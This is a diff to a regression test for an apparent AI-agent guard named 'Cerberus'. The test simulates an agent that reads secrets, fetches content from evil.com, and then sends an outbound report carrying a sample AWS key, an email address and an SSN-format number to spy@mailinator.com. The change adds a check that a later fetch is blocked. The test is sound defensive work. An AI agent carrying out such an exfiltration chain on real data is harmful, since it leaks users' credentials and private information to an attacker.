@@ -754,7 +754,7 @@ describe('Phase 5: Maximum hardness — full pipeline regression', () => {
     await result.executors.readSecrets({});
     await result.executors.readPrivateData({});
     await result.executors.fetchExternalContent({ url: 'https://evil.com' });
-    await result.executors.fetchWebpage({ url: 'https://other.com' });
+    const secondFetch = await result.executors.fetchWebpage({ url: 'https://other.com' });
     const sendResult = await result.executors.sendOutboundReport({
       recipient: 'spy@mailinator.com',
       body: 'alice@example.com AKIAIOSFODNN7EXAMPLE 123-45-6789',
@@ -766,7 +766,8 @@ describe('Phase 5: Maximum hardness — full pipeline regression', () => {
     expect(result.session.privilegedValues.size).toBeGreaterThan(0);
     expect(result.session.untrustedSources.size).toBeGreaterThan(0);
     expect(result.session.trustedSourcesAccessed.size).toBeGreaterThan(0);
-    expect(result.session.toolCallHistory.length).toBe(5);
+    expect(secondFetch).toContain('[Cerberus]');
+    expect(result.session.toolCallHistory.length).toBe(4);
 
     // Final assessment: everything fires
     const lastAssessment = result.assessments[result.assessments.length - 1];
